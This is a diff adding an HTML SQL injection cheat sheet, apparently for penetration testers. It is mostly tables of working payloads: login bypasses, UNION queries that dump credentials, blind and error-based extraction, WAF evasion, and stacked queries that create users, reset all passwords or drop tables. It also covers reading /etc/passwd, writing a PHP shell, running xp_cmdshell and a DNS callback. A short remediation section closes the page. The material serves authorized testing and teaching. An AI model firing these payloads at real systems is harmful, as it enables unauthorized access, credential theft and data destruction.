@@ -1,0 +1,391 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>SQL Injection Cheat Sheet — VulnSight</title>
+  <style>
+    :root {
+      --bg: #f3f5f8; --panel: #ffffff; --line: #e3e8ee;
+      --text: #152033; --muted: #5c6b7a; --subtle: #8a97a6;
+      --cyan: #155e8a; --blue: #1d6fa3;
+      --red: #c81e4a; --orange: #c85a12; --yellow: #b38600;
+      --green: #15803d; --purple: #6d28d9;
+    }
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      background: var(--bg); color: var(--text);
+      font-family: 'Segoe UI', system-ui, sans-serif;
+      font-size: 14px; line-height: 1.6;
+    }
+    .page { max-width: 1100px; margin: 0 auto; padding: 32px 20px 60px; }
+    header {
+      border-bottom: 1px solid var(--line);
+      padding-bottom: 20px; margin-bottom: 28px;
+    }
+    header h1 { font-size: 1.7rem; color: var(--cyan); margin-bottom: 4px; }
+    header p  { color: var(--muted); font-size: .85rem; }
+    .warning {
+      background: #fff6eb; border: 1px solid #f0d3a8; border-left: 4px solid var(--orange);
+      border-radius: 8px; padding: 12px 16px; margin-bottom: 28px; color: #7a4a12;
+      font-size: .85rem;
+    }
+    .grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(460px, 1fr)); gap: 20px; }
+    .card {
+      background: var(--panel); border: 1px solid var(--line);
+      border-radius: 12px; overflow: hidden;
+    }
+    .card-head {
+      padding: 12px 16px;
+      display: flex; align-items: center; gap: 10px;
+      border-bottom: 1px solid var(--line);
+    }
+    .card-head h2 { font-size: .92rem; font-weight: 600; }
+    .tag {
+      font-size: .65rem; font-weight: 700; text-transform: uppercase;
+      letter-spacing: .08em; padding: 2px 8px; border-radius: 20px;
+      color: #fff;
+    }
+    .tag-high   { background: var(--red); }
+    .tag-medium { background: var(--orange); }
+    .tag-low    { background: var(--yellow); }
+    .tag-info   { background: var(--cyan); }
+    .tag-bypass { background: var(--purple); color: #fff; }
+    .card-body  { padding: 14px 16px; }
+    table { width: 100%; border-collapse: collapse; font-size: .82rem; }
+    th {
+      text-align: left; font-size: .7rem; font-weight: 600;
+      text-transform: uppercase; letter-spacing: .07em;
+      color: var(--muted); padding: 0 0 8px;
+    }
+    td { padding: 5px 8px 5px 0; vertical-align: top; border-top: 1px solid var(--line); }
+    td:first-child { width: 50%; }
+    code {
+      background: #f4f7fa; border: 1px solid var(--line);
+      border-radius: 4px; padding: 2px 7px;
+      font-family: 'Fira Code', 'Cascadia Code', monospace;
+      font-size: .8rem; color: var(--cyan); word-break: break-all;
+    }
+    .note { color: var(--muted); font-size: .78rem; font-style: italic; }
+    .section-label {
+      font-size: .68rem; font-weight: 700; text-transform: uppercase;
+      letter-spacing: .12em; color: var(--subtle);
+      padding: 6px 0 4px; margin-top: 10px;
+    }
+    .full { grid-column: 1 / -1; }
+    footer { margin-top: 32px; color: var(--subtle); font-size: .78rem; text-align: center; }
+    @media print {
+      body { background: #fff; color: #111; }
+      .card { border-color: #ccc; background: #f9f9f9; }
+      code { background: #f0f0f0; color: #1a1a8c; border-color: #ccc; }
+      td { border-top-color: #ddd; }
+    }
+    @media (max-width: 640px) { .grid { grid-template-columns: 1fr; } }
+  </style>
+</head>
+<body>
+<div class="page">
+
+  <header>
+    <h1>&#x1F5E1; SQL Injection Cheat Sheet</h1>
+    <p>VulnSight &middot; For authorized penetration testing and security research only &middot; <strong>Use responsibly.</strong></p>
+  </header>
+
+  <div class="warning">
+    &#x26A0;&#xFE0F; <strong>Authorized use only.</strong> Only test systems you own or have explicit written permission to test.
+    Unauthorized SQL injection testing is illegal in most jurisdictions.
+  </div>
+
+  <div class="grid">
+
+    <!-- Detection -->
+    <div class="card">
+      <div class="card-head">
+        <span class="tag tag-info">Detection</span>
+        <h2>Basic Injection Test Payloads</h2>
+      </div>
+      <div class="card-body">
+        <p class="note" style="margin-bottom:10px">Append to any parameter. Watch for errors, different content, or delays.</p>
+        <table>
+          <tr><th>Payload</th><th>What to look for</th></tr>
+          <tr><td><code>'</code></td><td>SQL syntax error in response</td></tr>
+          <tr><td><code>''</code></td><td>Error disappears &rarr; injectable</td></tr>
+          <tr><td><code>`</code></td><td>MySQL-specific error</td></tr>
+          <tr><td><code>"</code></td><td>Error or different response</td></tr>
+          <tr><td><code>1 AND 1=1</code></td><td>Same response as normal</td></tr>
+          <tr><td><code>1 AND 1=2</code></td><td>Different/empty response</td></tr>
+          <tr><td><code>1 OR 1=1</code></td><td>More rows returned</td></tr>
+          <tr><td><code>1; SELECT SLEEP(5)--</code></td><td>5-second response delay</td></tr>
+          <tr><td><code>1' AND '1'='1</code></td><td>Same as normal (string context)</td></tr>
+          <tr><td><code>1' AND '1'='2</code></td><td>Different result (string context)</td></tr>
+        </table>
+      </div>
+    </div>
+
+    <!-- Auth Bypass -->
+    <div class="card">
+      <div class="card-head">
+        <span class="tag tag-high">High</span>
+        <h2>Authentication Bypass</h2>
+      </div>
+      <div class="card-body">
+        <p class="note" style="margin-bottom:10px">Try in login username/password fields.</p>
+        <table>
+          <tr><th>Username field</th><th>Effect</th></tr>
+          <tr><td><code>' OR '1'='1</code></td><td>Classic bypass</td></tr>
+          <tr><td><code>' OR '1'='1'--</code></td><td>Comment out password check</td></tr>
+          <tr><td><code>admin'--</code></td><td>Login as admin, comment pw</td></tr>
+          <tr><td><code>admin' #</code></td><td>MySQL comment variant</td></tr>
+          <tr><td><code>' OR 1=1--</code></td><td>Numeric condition bypass</td></tr>
+          <tr><td><code>') OR ('1'='1</code></td><td>Parenthesis close variant</td></tr>
+          <tr><td><code>' OR 'x'='x</code></td><td>Always-true string</td></tr>
+          <tr><td><code>" OR "1"="1</code></td><td>Double-quote context</td></tr>
+          <tr><td><code>1' OR '1' LIKE '1</code></td><td>LIKE operator bypass</td></tr>
+        </table>
+      </div>
+    </div>
+
+    <!-- UNION -->
+    <div class="card">
+      <div class="card-head">
+        <span class="tag tag-high">High</span>
+        <h2>UNION-Based Extraction</h2>
+      </div>
+      <div class="card-body">
+        <div class="section-label">Step 1 &mdash; Find column count</div>
+        <table>
+          <tr><th>Payload</th><th>Notes</th></tr>
+          <tr><td><code>' ORDER BY 1--</code></td><td>Increment until error</td></tr>
+          <tr><td><code>' UNION SELECT NULL--</code></td><td>Add NULLs until no error</td></tr>
+          <tr><td><code>' UNION SELECT NULL,NULL--</code></td><td>2 columns</td></tr>
+          <tr><td><code>' UNION SELECT NULL,NULL,NULL--</code></td><td>3 columns</td></tr>
+        </table>
+        <div class="section-label">Step 2 &mdash; Find string columns</div>
+        <table>
+          <tr><th>Payload</th><th>Notes</th></tr>
+          <tr><td><code>' UNION SELECT 'a',NULL--</code></td><td>First col is string?</td></tr>
+          <tr><td><code>' UNION SELECT NULL,'a'--</code></td><td>Second col is string?</td></tr>
+        </table>
+        <div class="section-label">Step 3 &mdash; Extract data</div>
+        <table>
+          <tr><th>Payload</th><th>Extracts</th></tr>
+          <tr><td><code>' UNION SELECT username,password FROM users--</code></td><td>Credentials</td></tr>
+          <tr><td><code>' UNION SELECT table_name,NULL FROM information_schema.tables--</code></td><td>All tables</td></tr>
+          <tr><td><code>' UNION SELECT column_name,NULL FROM information_schema.columns WHERE table_name='users'--</code></td><td>Columns in users</td></tr>
+        </table>
+      </div>
+    </div>
+
+    <!-- Blind -->
+    <div class="card">
+      <div class="card-head">
+        <span class="tag tag-medium">Medium</span>
+        <h2>Blind SQL Injection</h2>
+      </div>
+      <div class="card-body">
+        <div class="section-label">Boolean-based blind</div>
+        <table>
+          <tr><th>Payload</th><th>Notes</th></tr>
+          <tr><td><code>' AND 1=1--</code></td><td>True &rarr; normal response</td></tr>
+          <tr><td><code>' AND 1=2--</code></td><td>False &rarr; different response</td></tr>
+          <tr><td><code>' AND SUBSTRING(username,1,1)='a'--</code></td><td>Char-by-char extraction</td></tr>
+          <tr><td><code>' AND LENGTH(password)&gt;5--</code></td><td>Infer length</td></tr>
+          <tr><td><code>' AND ASCII(SUBSTRING(username,1,1))&gt;64--</code></td><td>Binary search</td></tr>
+        </table>
+        <div class="section-label">Time-based blind</div>
+        <table>
+          <tr><th>Payload</th><th>DB</th></tr>
+          <tr><td><code>'; IF(1=1) WAITFOR DELAY '0:0:5'--</code></td><td>MSSQL</td></tr>
+          <tr><td><code>' AND SLEEP(5)--</code></td><td>MySQL</td></tr>
+          <tr><td><code>'; SELECT pg_sleep(5)--</code></td><td>PostgreSQL</td></tr>
+          <tr><td><code>1; WAITFOR DELAY '0:0:5'--</code></td><td>MSSQL numeric</td></tr>
+        </table>
+      </div>
+    </div>
+
+    <!-- Error-based -->
+    <div class="card">
+      <div class="card-head">
+        <span class="tag tag-medium">Medium</span>
+        <h2>Error-Based Extraction</h2>
+      </div>
+      <div class="card-body">
+        <div class="section-label">MySQL</div>
+        <table>
+          <tr><th>Payload</th><th>Extracts</th></tr>
+          <tr><td><code>' AND EXTRACTVALUE(1,CONCAT(0x7e,version()))--</code></td><td>DB version</td></tr>
+          <tr><td><code>' AND UPDATEXML(1,CONCAT(0x7e,(SELECT user())),1)--</code></td><td>Current user</td></tr>
+        </table>
+        <div class="section-label">MSSQL</div>
+        <table>
+          <tr><th>Payload</th><th>Extracts</th></tr>
+          <tr><td><code>' AND 1=CONVERT(int,(SELECT TOP 1 table_name FROM information_schema.tables))--</code></td><td>Table name in error</td></tr>
+        </table>
+        <div class="section-label">PostgreSQL</div>
+        <table>
+          <tr><th>Payload</th><th>Extracts</th></tr>
+          <tr><td><code>' AND 1=CAST(version() AS int)--</code></td><td>Version in cast error</td></tr>
+        </table>
+      </div>
+    </div>
+
+    <!-- DB Fingerprint -->
+    <div class="card">
+      <div class="card-head">
+        <span class="tag tag-info">Info</span>
+        <h2>Database Fingerprinting</h2>
+      </div>
+      <div class="card-body">
+        <table>
+          <tr><th>Payload</th><th>Returns</th><th>DB</th></tr>
+          <tr><td><code>SELECT @@version</code></td><td>Version string</td><td>MySQL / MSSQL</td></tr>
+          <tr><td><code>SELECT version()</code></td><td>Version string</td><td>PostgreSQL / MySQL</td></tr>
+          <tr><td><code>SELECT banner FROM v$version</code></td><td>Oracle banner</td><td>Oracle</td></tr>
+          <tr><td><code>SELECT sqlite_version()</code></td><td>Version</td><td>SQLite</td></tr>
+          <tr><td><code>SELECT @@datadir</code></td><td>Data directory</td><td>MySQL</td></tr>
+          <tr><td><code>SELECT current_database()</code></td><td>DB name</td><td>PostgreSQL</td></tr>
+          <tr><td><code>SELECT DB_NAME()</code></td><td>DB name</td><td>MSSQL</td></tr>
+          <tr><td><code>SELECT user()</code></td><td>Current user</td><td>MySQL</td></tr>
+          <tr><td><code>SELECT current_user</code></td><td>Current user</td><td>PostgreSQL/MSSQL</td></tr>
+        </table>
+      </div>
+    </div>
+
+    <!-- Comment styles -->
+    <div class="card">
+      <div class="card-head">
+        <span class="tag tag-info">Syntax</span>
+        <h2>Comment Styles &amp; String Concat</h2>
+      </div>
+      <div class="card-body">
+        <table>
+          <tr><th>Comment</th><th>Works in</th><th>Notes</th></tr>
+          <tr><td><code>--</code></td><td>All</td><td>Needs trailing space in MySQL</td></tr>
+          <tr><td><code>-- -</code></td><td>All</td><td>Safer variant</td></tr>
+          <tr><td><code>#</code></td><td>MySQL</td><td>Hash comment</td></tr>
+          <tr><td><code>/*comment*/</code></td><td>All</td><td>Inline comment</td></tr>
+          <tr><td><code>/*!comment*/</code></td><td>MySQL</td><td>Conditional comment</td></tr>
+        </table>
+        <div class="section-label">String concatenation</div>
+        <table>
+          <tr><th>Syntax</th><th>DB</th></tr>
+          <tr><td><code>'a' || 'b'</code></td><td>Oracle / PostgreSQL / SQLite</td></tr>
+          <tr><td><code>'a' + 'b'</code></td><td>MSSQL</td></tr>
+          <tr><td><code>CONCAT('a','b')</code></td><td>MySQL</td></tr>
+        </table>
+      </div>
+    </div>
+
+    <!-- WAF bypass -->
+    <div class="card">
+      <div class="card-head">
+        <span class="tag tag-bypass">Bypass</span>
+        <h2>WAF &amp; Filter Evasion</h2>
+      </div>
+      <div class="card-body">
+        <div class="section-label">Whitespace / case tricks</div>
+        <table>
+          <tr><th>Normal</th><th>Evasion</th></tr>
+          <tr><td><code>UNION SELECT</code></td><td><code>UNiOn SeLeCt</code></td></tr>
+          <tr><td><code>UNION SELECT</code></td><td><code>UNION/**/SELECT</code></td></tr>
+          <tr><td><code>UNION SELECT</code></td><td><code>UNION%0ASELECT</code></td></tr>
+          <tr><td><code>OR 1=1</code></td><td><code>||1=1</code></td></tr>
+        </table>
+        <div class="section-label">Encoding</div>
+        <table>
+          <tr><th>Technique</th><th>Example</th></tr>
+          <tr><td>URL encode</td><td><code>%27</code> for <code>'</code></td></tr>
+          <tr><td>Double URL encode</td><td><code>%2527</code></td></tr>
+          <tr><td>Hex literal (MySQL)</td><td><code>0x61646d696e</code> = <code>admin</code></td></tr>
+        </table>
+      </div>
+    </div>
+
+    <!-- Stacked -->
+    <div class="card">
+      <div class="card-head">
+        <span class="tag tag-high">High</span>
+        <h2>Stacked Queries</h2>
+      </div>
+      <div class="card-body">
+        <p class="note" style="margin-bottom:8px">MSSQL, PostgreSQL, some MySQL. Blocked by PDO in PHP.</p>
+        <table>
+          <tr><th>Payload</th><th>Effect</th></tr>
+          <tr><td><code>'; INSERT INTO users VALUES('hack','hack')--</code></td><td>Create user</td></tr>
+          <tr><td><code>'; UPDATE users SET password='x' WHERE '1'='1'--</code></td><td>Mass pwd reset</td></tr>
+          <tr><td><code>'; DROP TABLE users--</code></td><td>Destroy table</td></tr>
+          <tr><td><code>'; SELECT pg_sleep(5)--</code></td><td>PostgreSQL time-based</td></tr>
+        </table>
+      </div>
+    </div>
+
+    <!-- Out-of-band -->
+    <div class="card">
+      <div class="card-head">
+        <span class="tag tag-high">High</span>
+        <h2>Out-of-Band &amp; File Operations</h2>
+      </div>
+      <div class="card-body">
+        <div class="section-label">MySQL</div>
+        <table>
+          <tr><th>Payload</th><th>Effect</th></tr>
+          <tr><td><code>' UNION SELECT LOAD_FILE('/etc/passwd')--</code></td><td>Read file (if FILE priv)</td></tr>
+          <tr><td><code>' INTO OUTFILE '/tmp/shell.php'--</code></td><td>Write file (if FILE priv)</td></tr>
+        </table>
+        <div class="section-label">MSSQL</div>
+        <table>
+          <tr><th>Payload</th><th>Effect</th></tr>
+          <tr><td><code>'; EXEC xp_cmdshell('whoami')--</code></td><td>OS command (if enabled)</td></tr>
+        </table>
+        <div class="section-label">PostgreSQL</div>
+        <table>
+          <tr><th>Payload</th><th>Effect</th></tr>
+          <tr><td><code>'; COPY (SELECT '') TO PROGRAM 'nslookup x.com'--</code></td><td>DNS OOB</td></tr>
+        </table>
+      </div>
+    </div>
+
+    <!-- Remediation -->
+    <div class="card full">
+      <div class="card-head">
+        <span class="tag tag-info">Defense</span>
+        <h2>Remediation Quick Reference</h2>
+      </div>
+      <div class="card-body">
+        <div style="display:grid;grid-template-columns:repeat(auto-fill,minmax(280px,1fr));gap:16px">
+          <div>
+            <div class="section-label">&#x2705; Parameterized queries (always)</div>
+            <table>
+              <tr><th>Lang</th><th>Pattern</th></tr>
+              <tr><td>Python</td><td><code>cursor.execute("SELECT * FROM u WHERE id=%s", (id,))</code></td></tr>
+              <tr><td>Java</td><td><code>ps.setString(1, username)</code></td></tr>
+              <tr><td>PHP PDO</td><td><code>$stmt->bindParam(':u', $user)</code></td></tr>
+              <tr><td>Node/pg</td><td><code>client.query('SELECT $1', [val])</code></td></tr>
+            </table>
+          </div>
+          <div>
+            <div class="section-label">&#x2705; ORM / Query builder</div>
+            <p class="note">Django ORM, SQLAlchemy, Hibernate, ActiveRecord &mdash; all parameterize by default. Never use raw() / execute() with f-strings.</p>
+            <div class="section-label">&#x2705; Least privilege DB accounts</div>
+            <p class="note">App DB user should only SELECT/INSERT/UPDATE on required tables. No FILE, xp_cmdshell, or superuser.</p>
+          </div>
+          <div>
+            <div class="section-label">&#x2705; Error suppression in prod</div>
+            <p class="note">Never expose raw DB errors to users. Log internally, show generic messages publicly.</p>
+            <div class="section-label">&#x2705; Input validation</div>
+            <p class="note">Allowlist expected values (integers, enums). Reject unexpected characters before they reach any query.</p>
+          </div>
+        </div>
+      </div>
+    </div>
+
+  </div>
+
+  <footer>
+    VulnSight SQL Injection Cheat Sheet &middot; Authorized security testing only &middot;
+    Based on OWASP Testing Guide, PortSwigger Web Academy, and PayloadsAllTheThings.
+  </footer>
+
+</div>
+</body>
+</html>
